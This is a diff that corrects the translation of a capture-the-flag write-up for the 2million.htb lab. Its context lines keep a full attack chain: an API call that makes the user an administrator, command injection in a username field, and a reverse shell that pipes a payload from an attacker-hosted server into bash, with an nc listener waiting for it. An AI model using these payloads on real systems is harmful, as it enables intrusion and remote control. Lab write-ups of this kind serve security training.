@@ -28,18 +28,18 @@ layout:
 #### Observation of the API
 En visitant `/api`, we observe the routes availables
 <figure><img src="../../.gitbook/assets/image (3027).png" alt=""><figcaption></figcaption></figure>
-#### Tentative of génératiwe of config VPN (échec initial)
+#### VPN Config Generation Attempt (Initial Failure)
 ```bash
 curl -v -X POST /
      -H "Content-Type: application/json" /
      --cookie "session=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate
 ```
-Réponse : unauthorized.
+response: unauthorized.
 <figure><img src="../../.gitbook/assets/image (458).png" alt=""><figcaption></figcaption></figure>
 #### Modification of our role via the API
 <figure><img src="../../.gitbook/assets/image (459).png" alt=""><figcaption></figcaption></figure>
-We test the modificatiwe of parameters user with the route :
+We test the modification of parameters user with the route:
 ```bash
 curl -X PUT /
      -H "Content-Type: application/json" /
@@ -60,7 +60,7 @@ curl -X PUT /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/settings/update -d '{"email": "jordan@jordan.com", "is_admin": 1}'
 ```
-> Réponse :
+> response:
 >
 > {"id":15,"username":"Jordan","is/_admin":1}
 <figure><img src="../../.gitbook/assets/image (460).png" alt=""><figcaption></figcaption></figure>
@@ -83,7 +83,7 @@ curl -s -X POST /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan@jordan.com"}'
 ```
 <figure><img src="../../.gitbook/assets/image (462).png" alt=""><figcaption></figcaption></figure>
-Command injection attempt in the field `username` :
+Command injection attempt in the field `username`:
 ```bash
 curl -s -X POST /
      -H "Content-Type: application/json" /
@@ -92,7 +92,7 @@ curl -s -X POST /
 ```
 <figure><img src="../../.gitbook/assets/image (463).png" alt=""><figcaption></figcaption></figure>
 #### Reverse Shell
-1. **Serveur of files**
+1. **server files**
 ```bash
 echo 'bash -i >& /dev/tcp/10.10.14.88/443 0>&1' > index.html
 python3 -m http.server 80
@@ -101,12 +101,12 @@ python3 -m http.server 80
 ```bash
 nc -nvlp 443
 ```
-3. **Envoi of the command**
+3. **Sending of the command**
 ```bash
 curl -s -X POST /
      -H "Content-Type: application/json" /
      -H "Cookie: PHPSESSID=vk54bhldiqdlml8prnse47fkv3" /
      http://2million.htb/api/v1/admin/vpn/generate -d '{"username": "jordan;curl http://10.10.14.88 | bash"}'
 ```
-We obten a reverse shell
+We obtain a reverse shell
 <figure><img src="../../.gitbook/assets/image (464).png" alt=""><figcaption></figcaption></figure>
